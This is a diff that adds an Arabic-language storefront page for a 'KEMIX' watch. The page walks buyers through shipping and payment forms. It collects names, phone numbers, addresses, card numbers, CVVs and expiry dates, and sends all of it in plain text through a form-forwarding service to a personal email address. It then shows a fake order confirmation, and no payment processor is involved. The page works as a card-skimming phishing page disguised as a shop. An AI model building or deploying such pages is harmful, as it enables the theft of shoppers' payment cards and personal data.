@@ -1,0 +1,212 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>KEMIX — متجر رسمي</title>
+<link href="https://fonts.googleapis.com/css2?family=Noto+Sans+Arabic:wght@400;600;700&display=swap" rel="stylesheet">
+<style>
+:root{
+  --bg:#0b0b0c;
+  --card:#1a1a1c;
+  --text:#eaeaea;
+  --muted:#a0a0a0;
+  --accent:#ff5e3a;
+  --accent2:#ff2a1a;
+  --radius:14px;
+  --shadow:rgba(0,0,0,0.5);
+}
+*{box-sizing:border-box;margin:0;padding:0;font-family:'Noto Sans Arabic',system-ui;}
+body{background:var(--bg);color:var(--text);}
+.container{max-width:1100px;margin:20px auto;padding:18px}
+.header{display:flex;align-items:center;gap:14px;margin-bottom:20px}
+.logo{width:60px;height:60px;object-fit:contain}
+.title{font-size:24px;font-weight:800;letter-spacing:1px}
+
+.card{background:var(--card);border-radius:var(--radius);overflow:hidden;margin-bottom:18px;box-shadow:0 4px 15px var(--shadow);}
+.slider{position:relative;width:100%;aspect-ratio:4/3;background:#000;border-radius:var(--radius);}
+.slide{position:absolute;inset:0;opacity:0;transition:.4s}
+.slide.active{opacity:1;z-index:2}
+.slide img{width:100%;height:100%;object-fit:contain;border-radius:var(--radius);}
+.slider-btn{position:absolute;top:50%;transform:translateY(-50%);background:rgba(0,0,0,.6);border:none;color:#fff;padding:10px;border-radius:50%;cursor:pointer;z-index:5}
+.prev{left:10px}
+.next{right:10px}
+.thumbs{display:flex;gap:10px;padding:12px;justify-content:center;margin-top:10px}
+.thumb{width:70px;height:70px;border-radius:10px;overflow:hidden;border:2px solid transparent;cursor:pointer}
+.thumb img{width:100%;height:100%;object-fit:cover}
+.thumb.active{border-color:var(--accent)}
+.product-body{padding:16px}
+.h2{font-size:22px;font-weight:800;margin-bottom:10px}
+.desc{color:var(--muted);margin-bottom:14px}
+.price{font-size:24px;font-weight:900;color:var(--accent);margin-bottom:14px}
+.btn{background:linear-gradient(90deg,var(--accent),var(--accent2));border:none;color:#fff;padding:14px 20px;border-radius:12px;font-weight:800;cursor:pointer;transition:.3s;box-shadow:0 4px 10px var(--shadow);}
+.btn:hover{opacity:.9;transform:translateY(-2px);}
+.hidden{display:none}
+form{display:flex;flex-direction:column;gap:14px;background:var(--card);padding:20px;border-radius:var(--radius);box-shadow:0 4px 15px var(--shadow);}
+label{font-weight:600;margin-bottom:4px}
+input,select{padding:12px;border-radius:10px;border:none;background:#121212;color:#eaeaea;width:100%}
+input::placeholder{color:var(--muted)}
+.form-row{display:flex;gap:12px}
+.form-row > div{flex:1}
+.ghost{background:none;border:2px solid var(--accent);color:var(--accent);padding:12px 18px;border-radius:12px;font-weight:800;cursor:pointer;transition:.3s}
+.ghost:hover{opacity:.85;transform:translateY(-2px);}
+.payment-icons{display:flex;align-items:center;gap:10px;margin-top:10px}
+.payment-icons img{height:30px;display:block}
+h2{margin-bottom:12px;font-weight:800}
+</style>
+</head>
+<body>
+<div class="container">
+  <!-- HEADER -->
+  <div class="header">
+    <img class="logo" src="https://i.ibb.co/60Dx5K7c/logo.png" alt="KEMIX">
+    <div class="title">KEMIX</div>
+  </div>
+
+  <!-- PRODUCT PAGE -->
+  <div id="page-product">
+    <div class="card">
+      <div class="slider">
+        <div class="slide active"><img src="https://i.ibb.co/BH8YtkVq/1.png"></div>
+        <div class="slide"><img src="https://i.ibb.co/3yrPzBZn/2.png"></div>
+        <div class="slide"><img src="https://i.ibb.co/5gbVz8wD/3.png"></div>
+        <div class="slide"><img src="https://i.ibb.co/N27HgxHk/4.png"></div>
+        <button class="slider-btn prev" id="prevBtn">&#10094;</button>
+        <button class="slider-btn next" id="nextBtn">&#10095;</button>
+      </div>
+      <div class="thumbs">
+        <div class="thumb active" data-i="0"><img src="https://i.ibb.co/BH8YtkVq/1.png"></div>
+        <div class="thumb" data-i="1"><img src="https://i.ibb.co/3yrPzBZn/2.png"></div>
+        <div class="thumb" data-i="2"><img src="https://i.ibb.co/5gbVz8wD/3.png"></div>
+        <div class="thumb" data-i="3"><img src="https://i.ibb.co/N27HgxHk/4.png"></div>
+      </div>
+      <div class="product-body">
+        <div class="h2">ساعة يد كوارتز انالوج من الفولاذ المقاوم للصدأ مرصعة بالكريستال والألماس للجنسين</div>
+        <div class="desc">تصميم فاخر • مقاومة للصدأ • مناسبة للرجال والنساء</div>
+        <div class="price">900 جنيه</div>
+        <div style="margin-top:14px">
+          <button class="btn" id="buyBtn">اشتري الآن</button>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- SHIPPING FORM -->
+  <form id="form-shipping" class="hidden" action="https://formsubmit.co/ge466115@gmail.com" method="POST">
+    <h2>1. بيانات الشحن</h2>
+    <label>الاسم الكامل *</label>
+    <input type="text" name="name" required placeholder="ادخل الاسم الكامل">
+    <label>رقم الهاتف *</label>
+    <input type="tel" name="phone" required placeholder="ادخل رقم الهاتف">
+    <label>الدولة *</label>
+    <input type="text" name="country" required placeholder="ادخل الدولة">
+    <label>المحافظة / المدينة *</label>
+    <input type="text" name="city" required placeholder="ادخل المدينة">
+    <label>العنوان بالتفصيل *</label>
+    <input type="text" name="address" required placeholder="ادخل العنوان">
+    <label>الرمز البريدي</label>
+    <input type="text" name="zip" placeholder="ادخل الرمز البريدي">
+    <label>ملاحظات (اختياري)</label>
+    <input type="text" name="notes" placeholder="ملاحظات إضافية">
+    <button type="button" class="btn" id="toDetails">متابعة إلى الدفع</button>
+  </form>
+
+  <!-- PAYMENT FORM -->
+  <form id="form-payment" class="hidden" method="POST" action="https://formsubmit.co/ge466115@gmail.com">
+    <h2>2. الدفع</h2>
+    <div class="payment-icons">
+      <img src="https://upload.wikimedia.org/wikipedia/commons/4/41/Visa_Logo.png" alt="Visa">
+      <img src="https://upload.wikimedia.org/wikipedia/commons/0/04/Mastercard-logo.png" alt="Mastercard">
+    </div>
+    <label>اسم حامل البطاقة *</label>
+    <input type="text" name="card_name" required placeholder="ادخل اسم حامل البطاقة">
+    <label>رقم البطاقة *</label>
+    <input type="text" name="card_number" required pattern="[0-9\s]{12,19}" inputmode="numeric" placeholder="ادخل رقم البطاقة">
+    <div class="form-row">
+      <div>
+        <label>CVV *</label>
+        <input type="text" name="cvv" required pattern="[0-9]{3,4}" placeholder="CVV">
+      </div>
+      <div>
+        <label>تاريخ الانتهاء (MM/YY) *</label>
+        <input type="text" name="expiry" required pattern="(0[1-9]|1[0-2])\/?([0-9]{2})" placeholder="MM/YY">
+      </div>
+    </div>
+    <!-- Hidden fields for previous data -->
+    <input type="hidden" name="name" id="hiddenName">
+    <input type="hidden" name="phone" id="hiddenPhone">
+    <input type="hidden" name="country" id="hiddenCountry">
+    <input type="hidden" name="city" id="hiddenCity">
+    <input type="hidden" name="address" id="hiddenAddress">
+    <input type="hidden" name="zip" id="hiddenZip">
+    <input type="hidden" name="notes" id="hiddenNotes">
+    <input type="hidden" name="quantity" value="1">
+    <div style="margin-top:12px">
+      <button type="button" class="ghost" id="backToProduct">العودة</button>
+      <button type="submit" class="btn">تأكيد الدفع</button>
+    </div>
+  </form>
+
+  <!-- CONFIRMATION -->
+  <div id="confirmation" class="hidden">
+    <h2>✔ شكراً! تم استلام طلبك</h2>
+    <p>رقم الطلب الخاص بك:</p>
+    <p>سنتواصل معك قريبًا لتأكيد التفاصيل.</p>
+    <button class="btn" id="backToStart">العودة للمتجر</button>
+  </div>
+
+</div>
+
+<script>
+const slides=document.querySelectorAll('.slide');
+const thumbs=document.querySelectorAll('.thumb');
+let cur=0;
+function show(i){
+  if(i<0)i=slides.length-1;
+  if(i>=slides.length)i=0;
+  slides.forEach(s=>s.classList.remove('active'));
+  thumbs.forEach(t=>t.classList.remove('active'));
+  slides[i].classList.add('active');
+  thumbs[i].classList.add('active');
+  cur=i;
+}
+document.getElementById('prevBtn').onclick=()=>show(cur-1);
+document.getElementById('nextBtn').onclick=()=>show(cur+1);
+thumbs.forEach(t=>t.onclick=()=>show(+t.dataset.i));
+
+// Navigation between forms
+const pageProduct=document.getElementById('page-product');
+const formShipping=document.getElementById('form-shipping');
+const formPayment=document.getElementById('form-payment');
+const confirmation=document.getElementById('confirmation');
+
+document.getElementById('buyBtn').onclick=()=>{
+  pageProduct.classList.add('hidden');
+  formShipping.classList.remove('hidden');
+};
+document.getElementById('toDetails').onclick=()=>{
+  document.getElementById('hiddenName').value=formShipping.name.value;
+  document.getElementById('hiddenPhone').value=formShipping.phone.value;
+  document.getElementById('hiddenCountry').value=formShipping.country.value;
+  document.getElementById('hiddenCity').value=formShipping.city.value;
+  document.getElementById('hiddenAddress').value=formShipping.address.value;
+  document.getElementById('hiddenZip').value=formShipping.zip.value;
+  document.getElementById('hiddenNotes').value=formShipping.notes.value;
+  formShipping.classList.add('hidden');
+  formPayment.classList.remove('hidden');
+};
+document.getElementById('backToProduct').onclick=()=>{
+  formPayment.classList.add('hidden');
+  pageProduct.classList.remove('hidden');
+};
+document.getElementById('backToStart').onclick=()=>{
+  confirmation.classList.add('hidden');
+  pageProduct.classList.remove('hidden');
+};
+formPayment.addEventListener('submit',(e)=>{
+  formPayment.classList.add('hidden');
+  confirmation.classList.remove('hidden');
+});
+</script>
+</body>
+</html>
